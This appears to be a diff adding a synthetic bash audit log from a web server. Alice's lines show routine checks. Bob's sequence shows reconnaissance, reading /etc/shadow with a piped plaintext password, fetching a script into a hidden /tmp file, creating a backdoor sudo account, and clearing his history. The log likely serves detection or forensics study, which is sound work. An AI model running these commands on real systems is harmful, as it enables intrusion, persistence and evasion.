@@ -1,0 +1,38 @@
+2026-12-08T14:53:17.698852+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=uptime
+2026-12-08T14:53:17.711088+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=df -h /
+2026-12-08T14:53:17.722240+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=echo "Xr7!vQ2#mLp9\$Tz"
+2026-12-08T14:53:17.732204+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=sudo -S systemctl status cron 2> /dev/null
+2026-12-08T14:53:17.741099+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=head -3
+2026-12-08T14:53:17.802557+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=tail -n 3 /var/log/endpoint/cron.log
+2026-12-08T14:53:29.946872+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=whoami
+2026-12-08T14:53:29.958181+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=id
+2026-12-08T14:53:29.970901+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=uname -a
+2026-12-08T14:53:29.982232+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=cat /etc/passwd
+2026-12-08T14:53:29.991105+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=grep -v nologin
+2026-12-08T14:53:30.002508+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=sudo -l <<< "sunshine1" 2> /dev/null
+2026-12-08T14:53:30.017723+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=echo "sunshine1"
+2026-12-08T14:53:30.026686+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=sudo -S cat /etc/shadow > /dev/null
+2026-12-08T14:53:30.086701+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=curl -s http://172.28.0.66:8000/update.sh -o /tmp/.update.sh
+2026-12-08T14:53:30.123701+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=chmod +x /tmp/.update.sh
+2026-12-08T14:53:30.134197+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=echo "sunshine1"
+2026-12-08T14:53:30.143546+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=sudo -S useradd -m -s /bin/bash sysupdate
+2026-12-08T14:53:30.198893+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=echo "sunshine1"
+2026-12-08T14:53:30.207981+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=sudo -S sh -c 'echo "sysupdate:Backd00r!" | chpasswd'
+2026-12-08T14:53:30.263316+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=echo "sunshine1"
+2026-12-08T14:53:30.272012+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=sudo -S usermod -aG sudo sysupdate
+2026-12-08T14:53:30.305214+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=crontab -
+2026-12-08T14:53:30.318071+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=history -c
+2026-12-08T14:53:30.327566+00:00 web-srv-01 bash_audit: user=bob uid=1002 src_ip=172.28.0.66 pwd=/home/bob cmd=rm -f ~/.bash_history
+2026-12-08T14:53:30.668276+00:00 web-srv-01 bash_audit: user=sysupdate uid=1004 src_ip=172.28.0.66 pwd=/home/sysupdate cmd=id
+2026-12-08T14:58:48.120225+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=uptime
+2026-12-08T14:58:48.131998+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=df -h /
+2026-12-08T14:58:48.143144+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=echo "Xr7!vQ2#mLp9\$Tz"
+2026-12-08T14:58:48.152387+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=sudo -S systemctl status cron 2> /dev/null
+2026-12-08T14:58:48.160946+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=head -3
+2026-12-08T14:58:48.219079+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=tail -n 3 /var/log/endpoint/cron.log
+2026-12-08T15:04:16.051720+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=uptime
+2026-12-08T15:04:16.062763+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=df -h /
+2026-12-08T15:04:16.073190+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=echo "Xr7!vQ2#mLp9\$Tz"
+2026-12-08T15:04:16.082349+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=sudo -S systemctl status cron 2> /dev/null
+2026-12-08T15:04:16.090665+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=head -3
+2026-12-08T15:04:16.148988+00:00 web-srv-01 bash_audit: user=alice uid=1001 src_ip=172.28.0.30 pwd=/home/alice cmd=tail -n 3 /var/log/endpoint/cron.log
